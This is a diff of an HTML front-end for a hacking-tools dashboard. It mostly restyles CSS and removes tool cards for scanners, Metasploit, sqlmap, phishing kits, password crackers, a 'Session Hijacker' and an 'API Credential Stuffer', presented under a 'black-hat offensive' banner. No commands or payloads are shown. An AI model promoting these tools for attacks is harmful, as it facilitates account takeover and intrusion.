@@ -3,1052 +3,1086 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>DX08 // MASTER ENTERPRISE CYBER LABS v180.0</title>
-    <link href="https://fonts.googleapis.com/css2?family=Courier+Prime:wght@400;700&display=swap" rel="stylesheet">
+    <title>DARKXCYBERXZ08 // CORE TERMINAL & MODULES</title>
+    <link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Orbitron:wght@500;700;900&family=Rajdhani:wght@500;600;700&display=swap" rel="stylesheet">
     <style>
         :root {
-            --primary: #00e5ff;
-            --offensive: #ff3366;
-            --defensive: #00ff66;
-            --terminal-text: #00ff66;
-            --bg-dark: #020408;
-            --panel-bg: rgba(2, 8, 14, 0.88);
-            --border-color: rgba(0, 229, 255, 0.25);
-            --accent-glow: rgba(0, 229, 255, 0.12);
+            --bg-base: #030708;
+            --bg-panel: rgba(7, 15, 18, 0.85);
+            --bg-card: rgba(10, 22, 26, 0.7);
+            --border-glow: rgba(0, 255, 136, 0.3);
+            --border-bright: #00ff88;
+            --accent-green: #00ff88;
+            --accent-cyan: #00e5ff;
+            --accent-red: #ff003c;
+            --accent-amber: #ffb700;
+            --text-main: #d1f7ea;
+            --text-dim: #5c8273;
+            --font-mono: 'Share Tech Mono', monospace;
+            --font-head: 'Orbitron', sans-serif;
+            --font-body: 'Rajdhani', sans-serif;
         }
 
-        * { box-sizing: border-box; margin: 0; padding: 0; }
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
 
         body {
-            background-color: var(--bg-dark);
-            background-image: 
-                radial-gradient(circle at 10% 15%, rgba(0, 229, 255, 0.08) 0%, transparent 40%),
-                radial-gradient(circle at 90% 85%, rgba(255, 51, 102, 0.06) 0%, transparent 40%),
-                linear-gradient(rgba(0, 229, 255, 0.035) 1px, transparent 1px),
-                linear-gradient(90deg, rgba(0, 229, 255, 0.035) 1px, transparent 1px);
-            background-size: 100% 100%, 100% 100%, 32px 32px, 32px 32px;
-            background-attachment: fixed;
-            color: #fff;
-            font-family: 'Courier Prime', monospace;
+            background-color: var(--bg-base);
+            color: var(--text-main);
+            font-family: var(--font-body);
             min-height: 100vh;
+            background-image: 
+                linear-gradient(rgba(0, 255, 136, 0.04) 1px, transparent 1px),
+                linear-gradient(90deg, rgba(0, 255, 136, 0.04) 1px, transparent 1px),
+                radial-gradient(ellipse at 50% 10%, rgba(0, 229, 255, 0.12) 0%, transparent 60%),
+                radial-gradient(ellipse at 50% 90%, rgba(0, 0, 0, 0.9) 0%, transparent 80%);
+            background-size: 32px 32px, 32px 32px, 100% 100%, 100% 100%;
+            background-attachment: fixed;
             overflow-x: hidden;
-            padding-bottom: 30px;
+            position: relative;
         }
 
-        .lab-container { max-width: 1560px; margin: 20px auto; padding: 0 20px; }
+        /* Ambient scanline */
+        body::after {
+            content: "";
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100vw;
+            height: 100vh;
+            background: repeating-linear-gradient(0deg, rgba(0,0,0,0.15), rgba(0,0,0,0.15) 1px, transparent 1px, transparent 2px);
+            pointer-events: none;
+            z-index: 999;
+        }
 
-        /* HEADER */
-        .lab-header {
-            background: var(--panel-bg);
-            border: 1px solid var(--border-color);
-            padding: 16px 22px;
-            border-radius: 6px;
-            margin-bottom: 16px;
+        /* Top Bar */
+        .top-nav {
             display: flex;
             justify-content: space-between;
             align-items: center;
-            flex-wrap: wrap;
-            gap: 12px;
+            padding: 18px 40px;
+            background: rgba(3, 10, 12, 0.9);
+            border-bottom: 1px solid var(--border-glow);
+            backdrop-filter: blur(10px);
+            position: sticky;
+            top: 0;
+            z-index: 100;
         }
-        .brand-logo { display: flex; align-items: center; gap: 14px; }
-        .logo-box {
-            width: 42px;
-            height: 42px;
-            background: rgba(0,229,255,0.1);
-            border: 1px solid var(--primary);
+
+        .brand {
             display: flex;
             align-items: center;
-            justify-content: center;
-            font-weight: bold;
-            color: var(--primary);
-            font-size: 14px;
-            border-radius: 4px;
-            box-shadow: 0 0 12px rgba(0,229,255,0.25);
+            gap: 15px;
+            font-family: var(--font-head);
+            font-size: 1.25rem;
+            letter-spacing: 2px;
+            color: var(--accent-green);
+            text-decoration: none;
         }
 
-        /* TABS */
-        .mode-bar { display: flex; gap: 12px; margin-bottom: 18px; flex-wrap: wrap; }
-        .mode-btn {
-            padding: 11px 20px;
-            font-family: 'Courier Prime', monospace;
-            font-size: 11px;
-            font-weight: bold;
+        .brand-badge {
+            font-size: 0.65rem;
+            background: rgba(0, 255, 136, 0.1);
+            border: 1px solid var(--accent-green);
+            color: var(--accent-green);
+            padding: 3px 8px;
+            border-radius: 3px;
+        }
+
+        .nav-links {
+            display: flex;
+            gap: 25px;
+            align-items: center;
+        }
+
+        .nav-links a {
+            color: var(--text-dim);
+            text-decoration: none;
+            font-family: var(--font-mono);
+            font-size: 0.95rem;
+            transition: all 0.2s ease;
+        }
+
+        .nav-links a:hover, .nav-links a.active {
+            color: var(--accent-cyan);
+            text-shadow: 0 0 8px var(--accent-cyan);
+        }
+
+        /* Main Container */
+        .container {
+            max-width: 1440px;
+            margin: 0 auto;
+            padding: 35px 30px 80px 30px;
+        }
+
+        /* Hero / Header */
+        .page-header {
+            margin-bottom: 30px;
+        }
+
+        .page-title {
+            font-family: var(--font-head);
+            font-size: 2.2rem;
+            font-weight: 900;
+            letter-spacing: 3px;
+            color: #ffffff;
+            display: flex;
+            align-items: center;
+            gap: 15px;
+        }
+
+        .page-title span {
+            color: var(--accent-green);
+            text-shadow: 0 0 15px var(--accent-green);
+        }
+
+        .page-subtitle {
+            font-family: var(--font-mono);
+            color: var(--text-dim);
+            margin-top: 8px;
+            font-size: 1rem;
+        }
+
+        /* Search & Category Filter Bar */
+        .filter-controls {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 15px;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 25px;
+            background: var(--bg-panel);
+            padding: 16px 20px;
+            border: 1px solid var(--border-glow);
+            border-radius: 6px;
+        }
+
+        .category-tabs {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 10px;
+        }
+
+        .tab-btn {
+            background: transparent;
+            border: 1px solid rgba(0, 255, 136, 0.2);
+            color: var(--text-dim);
+            font-family: var(--font-mono);
+            font-size: 0.85rem;
+            padding: 8px 16px;
             cursor: pointer;
             border-radius: 4px;
-            border: 1px solid;
-            transition: 0.25s;
-            text-transform: uppercase;
+            transition: all 0.2s;
             letter-spacing: 1px;
         }
-        .btn-white { background: rgba(0,255,102,0.06); color: var(--defensive); border-color: var(--defensive); }
-        .btn-white.active, .btn-white:hover { background: var(--defensive); color: #000; box-shadow: 0 0 18px var(--defensive); }
 
-        .btn-black { background: rgba(255,51,102,0.06); color: var(--offensive); border-color: var(--offensive); }
-        .btn-black.active, .btn-black:hover { background: var(--offensive); color: #000; box-shadow: 0 0 18px var(--offensive); }
+        .tab-btn:hover {
+            color: var(--accent-cyan);
+            border-color: var(--accent-cyan);
+            box-shadow: 0 0 10px rgba(0, 229, 255, 0.2);
+        }
 
-        .btn-ourtools { background: rgba(0, 229, 255, 0.08); color: var(--primary); border-color: var(--primary); }
-        .btn-ourtools.active, .btn-ourtools:hover { background: var(--primary); color: #000; box-shadow: 0 0 18px var(--primary); }
+        .tab-btn.active {
+            background: rgba(0, 255, 136, 0.15);
+            color: var(--accent-green);
+            border-color: var(--accent-green);
+            box-shadow: 0 0 12px rgba(0, 255, 136, 0.3);
+        }
 
-        .btn-blackdoor { background: rgba(255, 0, 128, 0.08); color: #ff0080; border-color: #ff0080; }
-        .btn-blackdoor.active, .btn-blackdoor:hover { background: #ff0080; color: #000; box-shadow: 0 0 18px #ff0080; }
+        .search-box {
+            position: relative;
+            min-width: 280px;
+        }
 
-        /* GRID */
-        .lab-grid { display: grid; grid-template-columns: 420px 1fr; gap: 18px; }
+        .search-box input {
+            width: 100%;
+            background: rgba(3, 8, 10, 0.9);
+            border: 1px solid var(--border-glow);
+            padding: 9px 15px 9px 35px;
+            color: var(--accent-green);
+            font-family: var(--font-mono);
+            font-size: 0.9rem;
+            border-radius: 4px;
+            outline: none;
+            transition: border-color 0.2s;
+        }
 
-        /* LEFT PANEL */
-        .sidebar-panel {
-            background: var(--panel-bg);
-            border: 1px solid var(--border-color);
-            padding: 16px;
+        .search-box input:focus {
+            border-color: var(--accent-cyan);
+            box-shadow: 0 0 10px rgba(0, 229, 255, 0.25);
+        }
+
+        .search-box::before {
+            content: ">";
+            position: absolute;
+            left: 12px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: var(--accent-green);
+            font-family: var(--font-mono);
+            font-weight: bold;
+        }
+
+        /* Workspace Grid: Left Modules List, Right Terminal */
+        .workspace {
+            display: grid;
+            grid-template-columns: 380px 1fr;
+            gap: 25px;
+            align-items: start;
+        }
+
+        @media (max-width: 1024px) {
+            .workspace {
+                grid-template-columns: 1fr;
+            }
+        }
+
+        /* Module Selector Panel */
+        .modules-panel {
+            background: var(--bg-panel);
+            border: 1px solid var(--border-glow);
             border-radius: 6px;
-            height: 820px;
+            padding: 20px;
+            max-height: 820px;
             overflow-y: auto;
         }
 
-        .section-header-title {
-            font-size: 11.5px;
-            font-weight: bold;
-            letter-spacing: 1px;
-            padding-bottom: 8px;
-            margin-bottom: 12px;
-            border-bottom: 1px dashed rgba(255,255,255,0.15);
-            text-transform: uppercase;
+        .modules-panel::-webkit-scrollbar {
+            width: 5px;
         }
-
-        .tool-category-name {
-            font-size: 10px;
-            color: var(--primary);
-            margin: 12px 0 6px 0;
-            text-transform: uppercase;
-            letter-spacing: 1.2px;
-            border-bottom: 1px solid rgba(0,229,255,0.15);
-            padding-bottom: 3px;
-        }
-
-        .tool-card {
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-            padding: 9px 12px;
-            margin: 6px 0;
-            background: rgba(0, 229, 255, 0.02);
-            border: 1px solid rgba(0, 229, 255, 0.15);
-            border-radius: 4px;
-            transition: 0.2s;
-        }
-        .tool-card:hover, .tool-card.selected {
-            background: var(--accent-glow);
-            border-color: var(--primary);
-            transform: translateX(3px);
-        }
-
-        .tool-info {
-            display: flex;
-            align-items: center;
-            gap: 10px;
-            cursor: pointer;
-            flex: 1;
-            color: #a5f3fc;
-            font-size: 11px;
-        }
-        .tool-info:hover { color: #fff; }
-
-        .tool-badge {
-            width: 28px;
-            height: 28px;
-            border-radius: 4px;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            font-size: 8px;
-            font-weight: bold;
-            text-transform: uppercase;
-            flex-shrink: 0;
-            border: 1px solid;
-        }
-        .badge-ai { color: #00e5ff; border-color: #00e5ff; background: rgba(0,229,255,0.15); }
-        .badge-def { color: var(--defensive); border-color: var(--defensive); background: rgba(0,255,102,0.1); }
-        .badge-off { color: var(--offensive); border-color: var(--offensive); background: rgba(255,51,102,0.1); }
-        .badge-custom { color: var(--primary); border-color: var(--primary); background: rgba(0,229,255,0.1); }
-        .badge-tunnel { color: #ff0080; border-color: #ff0080; background: rgba(255,0,128,0.1); }
-
-        .download-btn {
-            background: rgba(255, 255, 255, 0.05);
-            border: 1px solid var(--border-color);
-            color: #e0e0e0;
-            padding: 4px 8px;
-            font-size: 9px;
-            font-weight: bold;
-            cursor: pointer;
+        .modules-panel::-webkit-scrollbar-thumb {
+            background: var(--border-glow);
             border-radius: 3px;
-            font-family: inherit;
-            transition: 0.2s;
-            flex-shrink: 0;
-            margin-left: 8px;
-        }
-        .download-btn:hover {
-            background: var(--primary);
-            color: #000;
-            border-color: var(--primary);
-            box-shadow: 0 0 10px var(--primary);
         }
 
-        /* RIGHT PANEL: TERMINAL */
-        .workspace-panel {
-            background: rgba(1, 4, 8, 0.94);
-            border: 1px solid var(--border-color);
-            padding: 20px;
-            border-radius: 6px;
+        .section-label {
+            font-family: var(--font-head);
+            font-size: 0.75rem;
+            color: var(--accent-cyan);
+            letter-spacing: 2px;
+            text-transform: uppercase;
+            margin: 18px 0 10px 0;
+            padding-bottom: 5px;
+            border-bottom: 1px dashed rgba(0, 229, 255, 0.2);
+            display: flex;
+            justify-content: space-between;
+        }
+
+        .section-label:first-of-type {
+            margin-top: 0;
+        }
+
+        .module-card {
+            background: var(--bg-card);
+            border: 1px solid rgba(0, 255, 136, 0.12);
+            padding: 12px 15px;
+            border-radius: 4px;
+            margin-bottom: 10px;
+            cursor: pointer;
+            transition: all 0.2s ease;
+            position: relative;
+        }
+
+        .module-card:hover {
+            border-color: var(--accent-cyan);
+            transform: translateX(4px);
+            background: rgba(0, 229, 255, 0.06);
+        }
+
+        .module-card.active {
+            border-color: var(--accent-green);
+            background: rgba(0, 255, 136, 0.12);
+            box-shadow: 0 0 15px rgba(0, 255, 136, 0.2);
+        }
+
+        .module-card.active::before {
+            content: "";
+            position: absolute;
+            left: 0;
+            top: 0;
+            bottom: 0;
+            width: 3px;
+            background: var(--accent-green);
+            box-shadow: 0 0 8px var(--accent-green);
+        }
+
+        .module-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 4px;
+        }
+
+        .module-name {
+            font-family: var(--font-mono);
+            font-weight: bold;
+            font-size: 0.95rem;
+            color: #ffffff;
+        }
+
+        .module-tag {
+            font-family: var(--font-mono);
+            font-size: 0.65rem;
+            padding: 2px 6px;
+            border-radius: 3px;
+            text-transform: uppercase;
+        }
+
+        .tag-defensive {
+            background: rgba(0, 229, 255, 0.15);
+            border: 1px solid var(--accent-cyan);
+            color: var(--accent-cyan);
+        }
+
+        .tag-offensive {
+            background: rgba(255, 0, 60, 0.15);
+            border: 1px solid var(--accent-red);
+            color: var(--accent-red);
+        }
+
+        .tag-custom {
+            background: rgba(255, 183, 0, 0.15);
+            border: 1px solid var(--accent-amber);
+            color: var(--accent-amber);
+        }
+
+        .tag-core {
+            background: rgba(0, 255, 136, 0.15);
+            border: 1px solid var(--accent-green);
+            color: var(--accent-green);
+        }
+
+        .module-desc {
+            font-size: 0.82rem;
+            color: var(--text-dim);
+            line-height: 1.3;
+        }
+
+        /* Right Column: Console & Documentation */
+        .display-column {
             display: flex;
             flex-direction: column;
-            height: 820px;
-            box-shadow: inset 0 0 25px rgba(0,0,0,0.8);
+            gap: 20px;
         }
 
-        .terminal-header-bar {
+        /* Root Terminal Container */
+        .terminal-shell {
+            background: #010405;
+            border: 1px solid var(--border-glow);
+            border-radius: 6px;
+            box-shadow: 0 0 30px rgba(0, 0, 0, 0.8), 0 0 15px rgba(0, 255, 136, 0.1);
+            overflow: hidden;
+        }
+
+        .terminal-bar {
+            background: #050e12;
+            padding: 10px 18px;
             display: flex;
             justify-content: space-between;
             align-items: center;
-            margin-bottom: 12px;
-            border-bottom: 1px solid rgba(0,229,255,0.2);
-            padding-bottom: 8px;
+            border-bottom: 1px solid rgba(0, 255, 136, 0.2);
         }
 
-        .action-bar { display: flex; gap: 8px; margin-bottom: 12px; flex-wrap: wrap; }
-        .seq-btn {
-            background: rgba(0, 229, 255, 0.08);
-            border: 1px solid var(--border-color);
-            color: var(--primary);
-            padding: 7px 14px;
-            font-size: 11px;
-            cursor: pointer;
+        .terminal-dots {
+            display: flex;
+            gap: 7px;
+        }
+
+        .dot {
+            width: 11px;
+            height: 11px;
+            border-radius: 50%;
+        }
+
+        .dot-red { background: #ff4757; }
+        .dot-yellow { background: #ffa502; }
+        .dot-green { background: #2ed573; }
+
+        .terminal-title {
+            font-family: var(--font-mono);
+            font-size: 0.85rem;
+            color: var(--accent-green);
+            letter-spacing: 1px;
+        }
+
+        .terminal-actions {
+            display: flex;
+            gap: 10px;
+        }
+
+        .action-btn {
+            background: rgba(0, 255, 136, 0.08);
+            border: 1px solid var(--border-glow);
+            color: var(--accent-green);
+            font-family: var(--font-mono);
+            font-size: 0.75rem;
+            padding: 4px 10px;
             border-radius: 3px;
-            font-family: inherit;
-            transition: 0.2s;
-            font-weight: bold;
-        }
-        .seq-btn:hover, .seq-btn.active { background: var(--primary); color: #000; border-color: var(--primary); }
-
-        .copy-btn {
-            background: rgba(0, 229, 255, 0.1);
-            border: 1px solid var(--primary);
-            color: var(--primary);
-            padding: 5px 12px;
-            font-size: 10px;
             cursor: pointer;
-            border-radius: 3px;
-            font-family: inherit;
-            transition: 0.2s;
+            transition: all 0.2s;
         }
-        .copy-btn:hover { background: var(--primary); color: #000; }
 
-        .workspace-console {
-            flex: 1;
-            background: #000;
-            border: 1px solid rgba(0,229,255,0.25);
-            padding: 18px;
-            font-family: 'Courier Prime', monospace;
-            font-size: 12.5px;
-            color: var(--terminal-text);
+        .action-btn:hover {
+            background: var(--accent-green);
+            color: #000;
+            box-shadow: 0 0 8px var(--accent-green);
+        }
+
+        .terminal-output {
+            padding: 20px;
+            font-family: var(--font-mono);
+            font-size: 0.9rem;
+            line-height: 1.5;
+            color: #a4f4d2;
+            min-height: 380px;
+            max-height: 480px;
             overflow-y: auto;
-            line-height: 1.6;
-            border-radius: 4px;
             white-space: pre-wrap;
-            box-shadow: inset 0 0 15px rgba(0,0,0,0.9);
+            word-break: break-all;
+            background: rgba(2, 6, 8, 0.95);
         }
 
-        .workspace-input-group { display: flex; gap: 10px; margin-top: 14px; }
-        .workspace-input {
-            flex: 1;
-            background: #000;
-            border: 1px solid var(--border-color);
-            color: var(--primary);
-            padding: 12px 15px;
-            font-family: inherit;
-            font-size: 13px;
-            outline: none;
+        .terminal-output::-webkit-scrollbar {
+            width: 6px;
+        }
+        .terminal-output::-webkit-scrollbar-thumb {
+            background: rgba(0, 255, 136, 0.25);
+            border-radius: 3px;
+        }
+
+        /* Documentation & Execution Guide Cards */
+        .info-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 20px;
+        }
+
+        @media (max-width: 768px) {
+            .info-grid {
+                grid-template-columns: 1fr;
+            }
+        }
+
+        .info-card {
+            background: var(--bg-panel);
+            border: 1px solid var(--border-glow);
+            border-radius: 6px;
+            padding: 20px;
+        }
+
+        .info-card-header {
+            font-family: var(--font-head);
+            font-size: 0.9rem;
+            color: var(--accent-cyan);
+            letter-spacing: 1.5px;
+            margin-bottom: 12px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .info-card-header::before {
+            content: "//";
+            color: var(--accent-green);
+        }
+
+        .guide-box {
+            font-family: var(--font-mono);
+            font-size: 0.85rem;
+            line-height: 1.6;
+            color: var(--text-main);
+            background: rgba(0, 0, 0, 0.4);
+            padding: 14px;
             border-radius: 4px;
+            border-left: 2px solid var(--accent-cyan);
+            white-space: pre-wrap;
         }
-        .workspace-input:focus { border-color: var(--primary); box-shadow: 0 0 15px rgba(0, 229, 255, 0.3); }
 
-        .launch-btn {
-            padding: 12px 24px;
-            background: rgba(0, 229, 255, 0.15);
-            border: 1px solid var(--primary);
-            color: var(--primary);
-            font-family: inherit;
-            font-size: 11px;
-            font-weight: bold;
-            cursor: pointer;
-            border-radius: 4px;
-            transition: 0.3s;
+        .guide-box code {
+            color: var(--accent-green);
         }
-        .launch-btn:hover { background: var(--primary); color: #000; box-shadow: 0 0 20px var(--primary); }
 
-        .section-group { display: none; }
-        .section-group.active { display: block; }
+        .troubleshoot-box {
+            border-left-color: var(--accent-amber);
+            margin-top: 12px;
+        }
 
-        .back-link { display: inline-block; margin-bottom: 8px; color: var(--primary); font-size: 11px; text-decoration: none; }
-        .back-link:hover { text-shadow: 0 0 8px var(--primary); }
-
-        @media (max-width: 950px) {
-            .lab-grid { grid-template-columns: 1fr; }
-            .sidebar-panel, .workspace-panel { height: auto; min-height: 480px; }
+        .impact-box {
+            border-left-color: var(--accent-green);
         }
     </style>
 </head>
 <body>
 
-    <div class="lab-container">
-        <a href="index.html" class="back-link">&larr; [ RETURN TO HOME REPOSITORY ]</a>
+    <!-- Top Navigation -->
+    <header class="top-nav">
+        <a href="index.html" class="brand">
+            <span>DARKXCYBERXZ08</span>
+            <span class="brand-badge">ROOT v2.4</span>
+        </a>
+        <nav class="nav-links">
+            <a href="index.html">DASHBOARD</a>
+            <a href="labs.html" class="active">MODULES & LABS</a>
+            <a href="https://github.com" target="_blank">REMOTE SYNC</a>
+        </nav>
+    </header>
 
-        <!-- LAB HEADER -->
-        <div class="lab-header">
-            <div class="brand-logo">
-                <div class="logo-box">DX</div>
-                <div>
-                    <h2 style="font-size: 18px; color: #fff; letter-spacing: 1px;">DX08 ENTERPRISE CYBER LABS</h2>
-                    <p style="color: rgba(225,250,255,0.6); font-size: 11px;">Advanced Threat Intelligence & Autonomous AI Operations Suite</p>
-                </div>
+    <main class="container">
+        <!-- Header -->
+        <div class="page-header">
+            <h1 class="page-title">SYSTEM <span>MODULES</span> // OPERATIONAL CONSOLE</h1>
+            <p class="page-subtitle">> Select an active framework or module to mount commands, diagnostic telemetry, and runtime telemetry.</p>
+        </div>
+
+        <!-- Filter / Tabs -->
+        <div class="filter-controls">
+            <div class="category-tabs">
+                <button class="tab-btn active" onclick="filterCategory('all', this)">ALL_MODULES [16]</button>
+                <button class="tab-btn" onclick="filterCategory('core', this)">NEURAL_AI</button>
+                <button class="tab-btn" onclick="filterCategory('defensive', this)">RECON & AUDIT</button>
+                <button class="tab-btn" onclick="filterCategory('offensive', this)">RED-TEAM OPS</button>
+                <button class="tab-btn" onclick="filterCategory('custom', this)">DX08 ENGINES</button>
+                <button class="tab-btn" onclick="filterCategory('advanced', this)">TUNNEL & INJECTION</button>
             </div>
-            <div style="font-size: 11px; color: var(--primary); border: 1px solid var(--primary); padding: 6px 14px; border-radius: 4px; background: rgba(0,229,255,0.05); font-weight: bold;">
-                PAID ELITE // BLACK TUNNEL & EXCLUSIVE REPO UNLOCKED
+            <div class="search-box">
+                <input type="text" id="searchInput" placeholder="Filter module or syntax..." oninput="handleSearch()">
             </div>
         </div>
 
-        <!-- SECTION SELECTOR TABS -->
-        <div class="mode-bar">
-            <button type="button" class="mode-btn btn-white active" onclick="switchSection('white', this)">WHITE-HAT DEFENSIVE LAB</button>
-            <button type="button" class="mode-btn btn-black" onclick="switchSection('black', this)">BLACK-HAT OFFENSIVE LAB</button>
-            <button type="button" class="mode-btn btn-ourtools" onclick="switchSection('ourtools', this)">[OUR TOOLS // CUSTOM REPO]</button>
-            <button type="button" class="mode-btn btn-blackdoor" onclick="switchSection('blackdoor', this)">[BLACK TUNNEL & REPO]</button>
-        </div>
-
-        <!-- MAIN WORKSPACE GRID -->
-        <div class="lab-grid">
-
-            <!-- LEFT SIDEBAR -->
-            <div class="sidebar-panel">
-                
-                <!-- TOP AI CORE -->
-                <div class="tool-category-name">Autonomous Intelligence Hub</div>
-                <div class="tool-card" onclick="loadTool('ai_core', this)">
-                    <div class="tool-info">
-                        <div class="tool-badge badge-ai">AI</div>
-                        <div>
-                            <strong style="color: #fff;">00. DX08 Neural AI Core</strong>
-                            <div style="font-size: 9.5px; color: #88a0b0;">Automated threat evaluation & guidance</div>
-                        </div>
-                    </div>
-                </div>
-
-                <!-- SECTION 1: WHITE-HAT DEFENSIVE LAB -->
-                <div id="sec-white" class="section-group active" style="margin-top: 10px;">
-                    <div class="section-header-title" style="color: var(--defensive);">[DEFENSIVE & AUDITING TOOLS]</div>
-                    
-                    <div class="tool-category-name">Reconnaissance & Asset Audit</div>
-                    <div class="tool-card" onclick="loadTool('nmap', this)">
-                        <div class="tool-info">
-                            <div class="tool-badge badge-def">NM</div>
-                            <div>
-                                <strong style="color: #fff;">01. Nmap Network Scanner</strong>
-                                <div style="font-size: 9.5px; color: #88a0b0;">Port mapping & service discovery</div>
-                            </div>
-                        </div>
-                        <button type="button" class="download-btn" onclick="downloadToolScript('nmap', event)">DOWNLOAD</button>
-                    </div>
-
-                    <div class="tool-card" onclick="loadTool('gobuster', this)">
-                        <div class="tool-info">
-                            <div class="tool-badge badge-def">GO</div>
-                            <div>
-                                <strong style="color: #fff;">02. Gobuster URI Brute</strong>
-                                <div style="font-size: 9.5px; color: #88a0b0;">Web endpoint & directory discovery</div>
-                            </div>
-                        </div>
-                        <button type="button" class="download-btn" onclick="downloadToolScript('gobuster', event)">DOWNLOAD</button>
-                    </div>
-
-                    <div class="tool-card" onclick="loadTool('nikto', this)">
-                        <div class="tool-info">
-                            <div class="tool-badge badge-def">NIK</div>
-                            <div>
-                                <strong style="color: #fff;">03. Nikto Web Vulnerability</strong>
-                                <div style="font-size: 9.5px; color: #88a0b0;">Web server misconfiguration audit</div>
-                            </div>
-                        </div>
-                        <button type="button" class="download-btn" onclick="downloadToolScript('nikto', event)">DOWNLOAD</button>
-                    </div>
-
-                    <div class="tool-card" onclick="loadTool('enum4linux', this)">
-                        <div class="tool-info">
-                            <div class="tool-badge badge-def">ENUM</div>
-                            <div>
-                                <strong style="color: #fff;">04. Enum4linux SMB Audit</strong>
-                                <div style="font-size: 9.5px; color: #88a0b0;">Samba & Windows share enumeration</div>
-                            </div>
-                        </div>
-                        <button type="button" class="download-btn" onclick="downloadToolScript('enum4linux', event)">DOWNLOAD</button>
-                    </div>
-
-                    <div class="tool-card" onclick="loadTool('searchsploit', this)">
-                        <div class="tool-info">
-                            <div class="tool-badge badge-def">EXDB</div>
-                            <div>
-                                <strong style="color: #fff;">05. Searchsploit Exploit-DB</strong>
-                                <div style="font-size: 9.5px; color: #88a0b0;">Offline CVE & PoC database query</div>
-                            </div>
-                        </div>
-                        <button type="button" class="download-btn" onclick="downloadToolScript('searchsploit', event)">DOWNLOAD</button>
-                    </div>
-                </div>
-
-                <!-- SECTION 2: BLACK-HAT OFFENSIVE LAB -->
-                <div id="sec-black" class="section-group" style="margin-top: 10px;">
-                    <div class="section-header-title" style="color: var(--offensive);">[RED-TEAM ATTACK MATRIX]</div>
-
-                    <div class="tool-category-name">Exploitation Frameworks</div>
-                    <div class="tool-card" onclick="loadTool('metasploit', this)">
-                        <div class="tool-info">
-                            <div class="tool-badge badge-off">MSF</div>
-                            <div>
-                                <strong style="color: #fff;">01. Metasploit C2 Handler</strong>
-                                <div style="font-size: 9.5px; color: #88a0b0;">Reverse TCP & Meterpreter listener</div>
-                            </div>
-                        </div>
-                        <button type="button" class="download-btn" onclick="downloadToolScript('metasploit', event)">DOWNLOAD</button>
-                    </div>
-
-                    <div class="tool-card" onclick="loadTool('sqlmap', this)">
-                        <div class="tool-info">
-                            <div class="tool-badge badge-off">SQL</div>
-                            <div>
-                                <strong style="color: #fff;">02. Sqlmap DB Takeover</strong>
-                                <div style="font-size: 9.5px; color: #88a0b0;">Automated SQL injection audit</div>
-                            </div>
-                        </div>
-                        <button type="button" class="download-btn" onclick="downloadToolScript('sqlmap', event)">DOWNLOAD</button>
-                    </div>
-
-                    <div class="tool-category-name">Credential & Phishing</div>
-                    <div class="tool-card" onclick="loadTool('zphisher', this)">
-                        <div class="tool-info">
-                            <div class="tool-badge badge-off">ZPH</div>
-                            <div>
-                                <strong style="color: #fff;">03. Zphisher Social Engineering</strong>
-                                <div style="font-size: 9.5px; color: #88a0b0;">Phishing simulation & awareness lab</div>
-                            </div>
-                        </div>
-                        <button type="button" class="download-btn" onclick="downloadToolScript('zphisher', event)">DOWNLOAD</button>
-                    </div>
-
-                    <div class="tool-card" onclick="loadTool('hydra', this)">
-                        <div class="tool-info">
-                            <div class="tool-badge badge-off">HYD</div>
-                            <div>
-                                <strong style="color: #fff;">04. THC Hydra Bruteforce</strong>
-                                <div style="font-size: 9.5px; color: #88a0b0;">Parallelized network login tester</div>
-                            </div>
-                        </div>
-                        <button type="button" class="download-btn" onclick="downloadToolScript('hydra', event)">DOWNLOAD</button>
-                    </div>
-
-                    <div class="tool-card" onclick="loadTool('john', this)">
-                        <div class="tool-info">
-                            <div class="tool-badge badge-off">JOH</div>
-                            <div>
-                                <strong style="color: #fff;">05. John the Ripper Cracker</strong>
-                                <div style="font-size: 9.5px; color: #88a0b0;">CPU password hash cracking suite</div>
-                            </div>
-                        </div>
-                        <button type="button" class="download-btn" onclick="downloadToolScript('john', event)">DOWNLOAD</button>
-                    </div>
-
-                    <div class="tool-card" onclick="loadTool('hashcat', this)">
-                        <div class="tool-info">
-                            <div class="tool-badge badge-off">HASH</div>
-                            <div>
-                                <strong style="color: #fff;">06. Hashcat GPU Cracker</strong>
-                                <div style="font-size: 9.5px; color: #88a0b0;">GPU-accelerated hash analyzer</div>
-                            </div>
-                        </div>
-                        <button type="button" class="download-btn" onclick="downloadToolScript('hashcat', event)">DOWNLOAD</button>
-                    </div>
-                </div>
-
-                <!-- SECTION 3: OUR TOOLS // CUSTOM REPO -->
-                <div id="sec-ourtools" class="section-group" style="margin-top: 10px;">
-                    <div class="section-header-title" style="color: var(--primary);">[OUR TOOLS // CUSTOM REPO]</div>
-
-                    <div class="tool-category-name">Proprietary Frameworks</div>
-                    <div class="tool-card" onclick="loadTool('dx08_phish_core', this)">
-                        <div class="tool-info">
-                            <div class="tool-badge badge-custom">OT1</div>
-                            <div>
-                                <strong style="color: #fff;">01. DX08 Session Hijacker</strong>
-                                <div style="font-size: 9.5px; color: #88a0b0;">Token entropy & cookie inspector</div>
-                            </div>
-                        </div>
-                        <button type="button" class="download-btn" onclick="downloadToolScript('dx08_phish_core', event)">DOWNLOAD</button>
-                    </div>
-
-                    <div class="tool-card" onclick="loadTool('dx08_cred_stuffing', this)">
-                        <div class="tool-info">
-                            <div class="tool-badge badge-custom">OT2</div>
-                            <div>
-                                <strong style="color: #fff;">02. API Credential Stuffer</strong>
-                                <div style="font-size: 9.5px; color: #88a0b0;">Authentication rate-limit test daemon</div>
-                            </div>
-                        </div>
-                        <button type="button" class="download-btn" onclick="downloadToolScript('dx08_cred_stuffing', event)">DOWNLOAD</button>
-                    </div>
-                </div>
-
-                <!-- SECTION 4: BLACK TUNNEL & REPO -->
-                <div id="sec-blackdoor" class="section-group" style="margin-top: 10px;">
